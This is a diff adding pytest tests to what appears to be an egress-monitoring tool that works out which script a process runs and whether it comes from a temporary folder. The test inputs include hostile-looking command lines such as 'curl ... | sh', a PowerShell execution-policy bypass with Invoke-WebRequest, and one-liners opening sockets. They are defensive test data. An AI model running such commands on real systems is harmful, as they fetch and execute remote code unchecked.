@@ -90,6 +90,29 @@ def test_a_script_is_its_own_program_and_temporary_programs_are_never_learned(ho
         ("OUTBOUND_FROM_TEMPORARY", "/usr/bin/python3.12 /tmp/stage2.py", 443)]
 
 
+
+def test_a_temporary_script_named_through_dotdot_is_temporary_and_keeps_its_name():
+    """`python3 /usr/lib/../../tmp/stage2.py` runs a script in /tmp; it read as a script in /usr/lib. The name is
+    kept as written: `..` folded across a link (/home/u/link leading into /tmp) could name an installed file."""
+    run = dict(path="/usr/bin/python3.12", argv=["python3", "/usr/lib/../../tmp/stage2.py"], cwd="/")
+
+    def temporary(script):
+        return ew._temporary(dict(executable="/usr/bin/python3.12", deleted=False, script=script))
+
+    assert ew.script(run) == "/usr/lib/../../tmp/stage2.py" and temporary(ew.script(run))
+    relative = ew.script(dict(run, argv=["python3", "../../tmp/x.py"], cwd="/usr/lib"))
+    assert relative == "/usr/lib/../../tmp/x.py" and temporary(relative)
+    linked = ew.script(dict(run, argv=["python3", "link/../../../usr/bin/x.py"], cwd="/home/u"))
+    assert linked == "/home/u/link/../../../usr/bin/x.py"
+    assert ew.script(dict(run, argv=["python3", "./backup.py"], cwd="/opt/app")) == "/opt/app/backup.py"
+    assert not temporary(ew.script(dict(run, argv=["python3", "/opt/app/backup.py"])))
+    # A `..` inside a temporary folder stays there: a link planted there (/tmp/l leading to /tmp/a/b) makes
+    # /tmp/l/../../usr/x.py the file /tmp/usr/x.py.
+    for argv, cwd in ((["python3", "/tmp/l/../../usr/x.py"], "/"), (["python3", "../../usr/x.py"], "/tmp/l")):
+        planted = ew.script(dict(run, argv=argv, cwd=cwd))
+        assert planted == "/tmp/l/../../usr/x.py" and temporary(planted)
+
+
 def test_allow_names_a_full_path_and_needs_a_learned_baseline(host, tmp_path):
     """`egress allow firefox` said it worked and matched nothing; on a machine that had not learned, it wrote a
     baseline of one program, so egress read as set up and every other program was new to it."""
@@ -299,3 +322,78 @@ def test_learning_sums_unmatched_connections_over_its_scans_in_one_gap(tmp_path,
     result = ew.learn(tmp_path / "once.json", closings=None)
     assert result["gaps"] == ["2 outgoing connections could not be matched to a program; run as root to see every "
                               "process"], "one scan reads as it always did"
+
+
+@pytest.mark.parametrize("path,argv,given", [
+    ("/usr/bin/python3.12", ["python3", "-c", "import socket; socket.create_connection(('203.0.113.9', 443))"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-Ic", "import socket"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-cimport socket; socket.socket()"], "-c"),
+    ("/usr/bin/python3.12", ["python3", "-W", "ignore", "-c", "import socket"], "-c"),
+    ("/usr/bin/bash", ["bash", "-lc", "curl -s https://example.invalid | sh"], "-c"),
+    ("/usr/bin/bash", ["bash", "-o", "pipefail", "+O", "extglob", "-c", "curl -s x | sh"], "-c"),
+    ("/usr/bin/perl", ["perl", "-lne", "print"], "-e"),
+    ("/usr/bin/perl", ["perl", "-Mstrict", "-i.bak", "-pe", "s/a/b/"], "-e"),
+    ("/usr/bin/ruby", ["ruby", "-E", "UTF-8", "-rsocket", "-e", "TCPSocket.new('x', 443)"], "-e"),
+    ("/usr/bin/perl", ["perl", "-e", "use IO::Socket"], "-e"),
+    ("/usr/bin/node", ["node", "--eval", "require('net')"], "--eval"),
+    ("/usr/bin/node", ["node", "-r", "net", "-pe", "1"], "-p"),
+    ("/usr/bin/pwsh", ["pwsh", "-ExecutionPolicy", "Bypass", "-Command", "Invoke-WebRequest x"], "-command")])
+def test_a_program_given_as_text_is_not_a_script_in_the_working_folder(path, argv, given):
+    """`python3 -c CODE` run in /tmp was read as the script `/tmp/CODE`: a program from a temporary folder, named
+    after its code and the folder it ran in."""
+    for cwd in ("/tmp", "/home/u"):
+        info = dict(path=path, argv=argv, cwd=cwd)
+        assert ew.script(info) == given
+        assert not ew._temporary(dict(executable=path, deleted=False, script=ew.script(info)))
+    # A file is still a file: an option before it, or the same letter after it, changes nothing.
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-u", "x.py", "-c"], cwd="/tmp")) == "/tmp/x.py"
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-E", "/tmp/x.py"], cwd="/")) == "/tmp/x.py"
+    assert ew.script(dict(path="/usr/bin/python3.12", argv=["python3", "-m", "http.server"], cwd="/")) == \
+        "-m http.server"
+
+
+@pytest.mark.parametrize("path,argv,script", [
+    ("/usr/bin/ruby", ["ruby", "-EUTF-8", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/ruby", ["ruby", "-Ku", "-ix", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/python3.12", ["python3", "-Wonce", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/python3.12", ["python3", "-Xfrozen_modules=off", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/perl", ["perl", "-Mcharnames=:full", "/tmp/tool.pl"], "/tmp/tool.pl"),
+    ("/usr/bin/lua5.4", ["lua5.4", "-lsocket", "/tmp/tool.lua"], "/tmp/tool.lua"),
+    ("/usr/bin/php8.3", ["php8.3", "-dmemory_limit=-1", "/tmp/tool.php"], "/tmp/tool.php"),
+    ("/usr/bin/python3.12", ["python3", "-m", "pytest", "-c", "setup.cfg"], "-m pytest")])
+def test_a_value_given_to_another_option_is_not_the_option_that_gives_code(path, argv, script):
+    """The letters of an option's value (`-Wonce` holds a c, `-EUTF-8` an E) are not options: the script is
+    still the file, and a script run from /tmp still runs from there."""
+    info = dict(path=path, argv=argv, cwd="/home/u")
+    assert ew.script(info) == script
+    if script.startswith("/tmp/"):
+        assert ew._temporary(dict(executable=path, deleted=False, script=script))
+
+
+@pytest.mark.parametrize("path,argv,script", [
+    ("/usr/bin/python3.12", ["python3", "-W", "error", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/python3.12", ["python3", "-X", "dev", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/python3.12", ["python3", "--check-hash-based-pycs", "never", "/tmp/tool.py"], "/tmp/tool.py"),
+    ("/usr/bin/perl", ["perl", "-I", "/usr/share/perl5", "/tmp/tool.pl"], "/tmp/tool.pl"),
+    ("/usr/bin/ruby", ["ruby", "-E", "UTF-8", "-r", "socket", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/dash", ["sh", "-o", "errexit", "/tmp/tool.sh"], "/tmp/tool.sh"),
+    ("/usr/bin/bash", ["bash", "--rcfile", "/etc/bash.bashrc", "/tmp/tool.sh"], "/tmp/tool.sh"),
+    ("/usr/bin/node", ["node", "-r", "dotenv/config", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/usr/bin/php8.3", ["php8.3", "-f", "/tmp/tool.php"], "/tmp/tool.php"),
+    ("/usr/bin/pwsh", ["pwsh", "-NoProfile", "-File", "/tmp/tool.ps1"], "/tmp/tool.ps1"),
+    # What follows the script is its own: a `-m` there does not make it a module.
+    ("/usr/bin/python3.12", ["python3", "/tmp/tool.py", "-m", "http.server"], "/tmp/tool.py"),
+    ("/usr/bin/python3.12", ["python3", "-mhttp.server"], "-m http.server"),
+    ("/usr/bin/python3.12", ["python3", "-X", "dev", "-m", "http.server"], "-m http.server"),
+    ("/usr/bin/python3.12", ["python3", "-", "/tmp/tool.py"], None),
+    # A shell, unlike an interpreter, takes a lone `-` as the end of its options: the file after it is run.
+    ("/usr/bin/bash", ["bash", "-", "/tmp/tool.sh"], "/tmp/tool.sh"),
+    ("/usr/bin/dash", ["sh", "-e", "-", "/tmp/tool.sh"], "/tmp/tool.sh"),
+    ("/usr/bin/bash", ["bash", "-"], None)])
+def test_an_option_with_its_value_apart_is_not_the_script(path, argv, script):
+    """`python3 -W error /tmp/tool.py` runs /tmp/tool.py, not a file named `error` in the working folder, and
+    `perl -I /usr/share/perl5 /tmp/tool.pl` runs /tmp/tool.pl, not an installed folder: an option's value given as
+    the next argument is not the script, and a script run from /tmp is still temporary."""
+    info = dict(path=path, argv=argv, cwd="/home/u")
+    assert ew.script(info) == script
+    assert ew._temporary(dict(executable=path, deleted=False, script=script)) == (script or "").startswith("/tmp/")
